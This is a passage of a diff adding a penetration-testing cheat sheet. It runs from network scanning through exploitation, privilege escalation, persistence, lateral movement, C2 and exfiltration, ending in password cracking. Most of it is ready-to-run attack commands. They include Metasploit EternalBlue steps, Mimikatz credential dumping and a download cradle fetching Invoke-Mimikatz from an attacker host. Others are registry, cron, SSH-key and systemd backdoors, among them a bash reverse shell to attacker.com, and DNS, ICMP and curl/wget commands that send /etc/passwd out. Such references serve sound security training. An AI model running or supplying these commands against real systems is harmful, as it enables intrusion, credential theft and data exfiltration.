+nmap -sT -p- target              # Full TCP scan
+nmap -sU --top-ports 100 target  # UDP scan
+nmap -sA target                   # ACK scan (firewall mapping)
+
+# Script scanning
+nmap --script vuln target
+nmap --script smb-enum* target
+
+# Speed/stealth balance
+nmap -T0 target                   # Paranoid (slowest)
+nmap -T4 target                   # Aggressive (faster)
+
+# Output formats
+nmap target -oA results          # All formats
+nmap target -oX results.xml      # XML for parsing
+```
+
+##### Service Enumeration
+```bash
+# SMB/NetBIOS
+enum4linux -a target
+smbclient -L //target
+nbtscan 192.168.1.0/24
+rpcclient -U "" target
+
+# SNMP
+snmpwalk -c public -v1 target
+onesixtyone -c community.txt target
+
+# LDAP
+ldapsearch -x -h target -s base
+
+# Web
+nikto -h http://target
+dirb http://target
+gobuster dir -u http://target -w wordlist.txt
+```
+
+### Exploitation Phase
+
+#### Initial Access Vectors
+- **External**: Phishing, web exploits, exposed services
+- **Physical**: USB drops, badge cloning, tailgating
+- **Supply Chain**: Compromise vendor/partner
+- **Insider**: Malicious/compromised employee
+
+#### Web Exploitation Tools
+```bash
+# SQL Injection
+sqlmap -u "http://target/page?id=1" --dump
+
+# Command injection test
+curl "http://target/ping?ip=127.0.0.1;id"
+
+# Directory traversal
+curl "http://target/file?path=../../../etc/passwd"
+```
+
+#### Metasploit Framework
+```ruby
+# Basic workflow
+msfconsole
+search type:exploit platform:windows
+use exploit/windows/smb/ms17_010_eternalblue
+show options
+set RHOSTS 192.168.1.100
+set LHOST 192.168.1.200
+exploit
+
+# Meterpreter commands
+sysinfo                 # System information
+getuid                  # Current user
+hashdump               # Dump password hashes
+screenshot             # Capture screen
+keyscan_start          # Keylogger
+migrate 1234           # Migrate to PID
+getsystem              # Privilege escalation
+persistence            # Install persistence
+```
+
+#### Manual Exploitation
+```bash
+# Compile exploit
+gcc -o exploit 44298.c
+./exploit
+
+# Cross-compile for Windows
+i686-w64-mingw32-gcc exploit.c -o exploit.exe
+
+# Python exploitation
+python exploit.py target 445
+```
+
+### Post-Exploitation
+
+#### Windows Privilege Escalation
+
+##### Enumeration
+```powershell
+# System information
+systeminfo
+whoami /priv
+net users
+net localgroup administrators
+
+# Find passwords
+findstr /si password *.txt *.xml *.config
+reg query HKLM /f password /t REG_SZ /s
+
+# Check patches
+wmic qfe
+
+# Services
+sc query
+accesschk.exe -uwcqv "Authenticated Users" *
+
+# Scheduled tasks
+schtasks /query /fo LIST /v
+
+# Startup programs
+reg query HKLM\Software\Microsoft\Windows\CurrentVersion\Run
+```
+
+##### Common Escalation Techniques
+1. **Unquoted Service Paths**: Spaces in path without quotes
+2. **Weak Service Permissions**: Modify service binary
+3. **AlwaysInstallElevated**: MSI files run as SYSTEM
+4. **Token Impersonation**: SeImpersonatePrivilege abuse
+5. **DLL Hijacking**: Replace/add malicious DLL
+6. **Kernel Exploits**: MS16-032, MS17-010
+
+##### Credential Harvesting
+```powershell
+# Mimikatz
+mimikatz# privilege::debug
+mimikatz# sekurlsa::logonpasswords
+mimikatz# lsadump::sam
+mimikatz# lsadump::lsa /patch
+
+# PowerShell
+IEX(New-Object Net.WebClient).downloadString('http://attacker/Invoke-Mimikatz.ps1')
+Invoke-Mimikatz -DumpCreds
+
+# Windows Credential Manager
+cmdkey /list
+runas /savecred /user:admin cmd
+```
+
+#### Linux Privilege Escalation
+
+##### Enumeration
+```bash
+# System info
+uname -a
+cat /etc/issue
+cat /proc/version
+
+# User info
+id
+whoami
+sudo -l
+cat /etc/passwd
+cat /etc/group
+
+# Find SUID binaries
+find / -perm -4000 2>/dev/null
+
+# Capabilities
+getcap -r / 2>/dev/null
+
+# Cron jobs
+cat /etc/crontab
+ls -la /etc/cron*
+
+# Running processes
+ps aux
+pspy  # Monitor processes without root
+
+# Network connections
+netstat -tulpn
+ss -tulpn
+
+# Interesting files
+find / -name "*.txt" -o -name "*.conf" 2>/dev/null
+```
+
+##### Common Escalation Techniques
+1. **SUID Binaries**: GTFOBins exploitation
+2. **Sudo Misconfiguration**: sudo -l abuse
+3. **Cron Jobs**: Writable scripts/paths
+4. **Kernel Exploits**: DirtyCOW, PwnKit
+5. **Capabilities**: CAP_SETUID abuse
+6. **Docker Escape**: Privileged containers
+7. **NFS Root Squashing**: no_root_squash
+
+##### Example SUID Exploitation
+```bash
+# Find SUID binary
+find / -perm -4000 2>/dev/null
+
+# If find has SUID:
+find /etc/passwd -exec /bin/sh \;
+
+# If vim has SUID:
+vim -c ':!sh'
+
+# If python has SUID:
+python -c 'import os; os.setuid(0); os.system("/bin/sh")'
+```
+
+### Persistence Mechanisms
+
+#### Windows Persistence
+
+##### Registry Persistence
+```batch
+# Run keys
+reg add HKLM\Software\Microsoft\Windows\CurrentVersion\Run /v Backdoor /t REG_SZ /d "C:\Windows\backdoor.exe"
+reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v Backdoor /t REG_SZ /d "C:\Windows\backdoor.exe"
+
+# Winlogon
+reg add "HKLM\Software\Microsoft\Windows NT\CurrentVersion\Winlogon" /v Userinit /d "C:\Windows\system32\userinit.exe,C:\Windows\backdoor.exe" /f
+```
+
+##### Scheduled Tasks
+```powershell
+# PowerShell
+$Action = New-ScheduledTaskAction -Execute "powershell.exe" -Argument "-WindowStyle Hidden -File C:\Windows\backdoor.ps1"
+$Trigger = New-ScheduledTaskTrigger -AtStartup
+Register-ScheduledTask -TaskName "SystemUpdate" -Trigger $Trigger -Action $Action -RunLevel Highest
+
+# Command line
+schtasks /create /tn "SystemUpdate" /tr "C:\Windows\backdoor.exe" /sc onlogon /ru System /rl highest
+```
+
+##### Service Persistence
+```batch
+# Create service
+sc create Backdoor binPath= "C:\Windows\backdoor.exe" start= auto
+sc start Backdoor
+
+# WMI Event Subscription (Advanced)
+wmic /namespace:"\\root\subscription" PATH __EventFilter CREATE Name="TestFilter", EventNameSpace="root\cimv2", QueryLanguage="WQL", Query="SELECT * FROM __InstanceModificationEvent WITHIN 60 WHERE TargetInstance ISA 'Win32_PerfFormattedData_PerfOS_System'"
+```
+
+#### Linux Persistence
+
+##### Cron Persistence
+```bash
+# User crontab
+(crontab -l 2>/dev/null; echo "* * * * * /tmp/backdoor.sh") | crontab -
+
+# System crontab
+echo "* * * * * root /tmp/backdoor.sh" >> /etc/crontab
+
+# Cron directories
+echo "bash /tmp/backdoor.sh" > /etc/cron.hourly/backup
+chmod +x /etc/cron.hourly/backup
+```
+
+##### SSH Persistence
+```bash
+# Add SSH key
+mkdir -p ~/.ssh
+echo "ssh-rsa AAAA... attacker@kali" >> ~/.ssh/authorized_keys
+chmod 600 ~/.ssh/authorized_keys
+
+# SSH config backdoor
+echo "PermitRootLogin yes" >> /etc/ssh/sshd_config
+echo "PubkeyAuthentication yes" >> /etc/ssh/sshd_config
+```
+
+##### Systemd Persistence
+```bash
+# Create service file
+cat << EOF > /etc/systemd/system/backdoor.service
+[Unit]
+Description=System Monitoring Service
+
+[Service]
+ExecStart=/bin/bash -c 'bash -i >& /dev/tcp/attacker.com/4444 0>&1'
+Restart=always
+RestartSec=60
+
+[Install]
+WantedBy=multi-user.target
+EOF
+
+# Enable service
+systemctl daemon-reload
+systemctl enable backdoor.service
+systemctl start backdoor.service
+```
+
+### Lateral Movement
+
+#### Windows Lateral Movement
+
+##### Pass-the-Hash (PtH)
+```bash
+# Using mimikatz
+mimikatz# sekurlsa::pth /user:Administrator /domain:target.local /ntlm:64f12cddaa88057e06a81b54e73b949b
+
+# Using pth-toolkit
+pth-winexe -U Administrator%aad3b435b51404eeaad3b435b51404ee:64f12cddaa88057e06a81b54e73b949b //192.168.1.100 cmd
+```
+
+##### PowerShell Remoting
+```powershell
+# Enable remoting
+Enable-PSRemoting -Force
+
+# Create session
+$cred = Get-Credential
+Enter-PSSession -ComputerName TARGET -Credential $cred
+
+# Execute command
+Invoke-Command -ComputerName TARGET -ScriptBlock {whoami}
+```
+
+##### WMI/WMIC
+```batch
+# Remote execution
+wmic /node:target /user:Administrator /password:Pass123 process call create "cmd.exe /c whoami > C:\output.txt"
+
+# PowerShell WMI
+Invoke-WmiMethod -ComputerName target -Credential $cred -Class Win32_Process -Name Create -ArgumentList "powershell.exe -enc BASE64"
+```
+
+##### RDP
+```bash
+# Enable RDP
+reg add "HKLM\System\CurrentControlSet\Control\Terminal Server" /v fDenyTSConnections /t REG_DWORD /d 0 /f
+netsh advfirewall firewall set rule group="remote desktop" new enable=Yes
+
+# Connect
+xfreerdp /u:Administrator /p:password /v:192.168.1.100
+```
+
+#### Linux Lateral Movement
+
+##### SSH
+```bash
+# SSH with key
+ssh -i id_rsa user@target
+
+# SSH with password
+sshpass -p 'password' ssh user@target
+
+# SSH tunneling
+ssh -L 3306:localhost:3306 user@target  # Local port forward
+ssh -R 4444:localhost:4444 user@target  # Remote port forward
+ssh -D 1080 user@target                  # SOCKS proxy
+```
+
+##### Pivoting Techniques
+```bash
+# Metasploit
+meterpreter > run autoroute -s 192.168.2.0/24
+meterpreter > background
+msf > use auxiliary/server/socks4a
+
+# SSH ProxyChains
+# Edit /etc/proxychains.conf
+socks5 127.0.0.1 1080
+# Then use:
+proxychains nmap -sT target
+
+# Chisel (HTTP tunneling)
+# On attacker:
+./chisel server -p 8000 --reverse
+# On target:
+./chisel client attacker:8000 R:1080:socks
+```
+
+### Command & Control (C2)
+
+#### C2 Infrastructure
+- **Domain Fronting**: Hide C2 traffic behind CDNs
+- **DNS Tunneling**: Data exfiltration via DNS
+- **HTTPS**: Encrypted communication
+- **Malleable Profiles**: Customize C2 traffic
+
+#### Popular C2 Frameworks
+1. **Cobalt Strike**: Commercial, advanced features
+2. **Empire**: PowerShell and Python post-exploitation
+3. **Metasploit**: Open source, widely used
+4. **Havoc**: Modern open source C2
+5. **Sliver**: Golang-based, cross-platform
+6. **Covenant**: .NET-based
+7. **PoshC2**: PowerShell focused
+
+#### C2 Setup Example
+```bash
+# Empire setup
+./empire
+listeners
+uselistener http
+set Host http://192.168.1.100:8080
+execute
+agents
+
+# Generate stager
+usestager windows/launcher_bat
+set Listener http
+execute
+
+# Interact with agent
+agents
+interact AGENT_NAME
+sysinfo
+```
+
+#### C2 Evasion Techniques
+- **Jitter**: Random delays between beacons
+- **Sleep**: Long sleep times
+- **Domain generation algorithms (DGA)**
+- **Encrypted channels**
+- **Legitimate protocols (DNS, HTTPS)**
+
+### Data Exfiltration
+
+#### Covert Channels
+```bash
+# DNS exfiltration
+for file in *.txt; do 
+    base64 $file | xxd -p -c 16 | while read line; do 
+        dig $line.attacker.com
+    done
+done
+
+# ICMP exfiltration
+hping3 attacker.com --icmp --sign secretkey --file /etc/passwd
+
+# HTTP POST
+curl -X POST -d @sensitive.data https://attacker.com/upload
+```
+
+#### Living Off the Land (LOLBins)
+```batch
+# Windows - certutil
+certutil -urlcache -f http://attacker.com/file.exe file.exe
+
+# Windows - bitsadmin
+bitsadmin /transfer job http://attacker.com/file.exe C:\file.exe
+
+# Linux - curl/wget
+curl https://attacker.com/data -d @/etc/passwd
+wget --post-file=/etc/passwd https://attacker.com/
+```
+
+---
+
+## Cryptography & Authentication
+
+### Cryptographic Fundamentals
+
+#### Encryption Types
+- **Symmetric**: Same key encrypts/decrypts (AES, DES, 3DES)
+- **Asymmetric**: Public/private key pairs (RSA, ECC)
+- **Hashing**: One-way functions (MD5, SHA1, SHA256, bcrypt)
+
+#### Common Algorithms
+- **AES**: Advanced Encryption Standard (128/192/256-bit)
+- **RSA**: Public key encryption (2048/4096-bit common)
+- **DES/3DES**: Legacy, deprecated
+- **Diffie-Hellman**: Key exchange protocol
+- **ECC**: Elliptic Curve Cryptography
+- **ChaCha20**: Stream cipher
+
+### Password Cracking
+
+#### Hash Types & Formats
+```
+# Common hash formats
+MD5:        32 hex characters
+SHA1:       40 hex characters  
+SHA256:     64 hex characters
+NTLM:       32 hex characters
+bcrypt:     $2a$10$... format
+SHA512crypt: $6$... format
+```
+
+#### Cracking Tools & Techniques
+
+##### Hashcat
+```bash
+# Identify hash type
+hashcat --example-hashes | grep -B2 "HASH"
+
+# Dictionary attack
+hashcat -m 0 -a 0 hash.txt wordlist.txt         # MD5
+hashcat -m 1000 -a 0 hash.txt wordlist.txt      # NTLM
+hashcat -m 1800 -a 0 hash.txt wordlist.txt      # SHA512 Unix
+
+# Brute force
+hashcat -m 0 -a 3 hash.txt ?a?a?a?a?a?a        # 6 char all
+hashcat -m 0 -a 3 hash.txt ?u?l?l?l?d?d?d      # Mask attack
+
+# Rule-based
+hashcat -m 0 -a 0 hash.txt wordlist.txt -r best64.rule
+
+# Combination
+hashcat -m 0 -a 1 hash.txt wordlist1.txt wordlist2.txt
+
+# Hybrid
+hashcat -m 0 -a 6 hash.txt wordlist.txt ?a?a   # Word + 2 chars
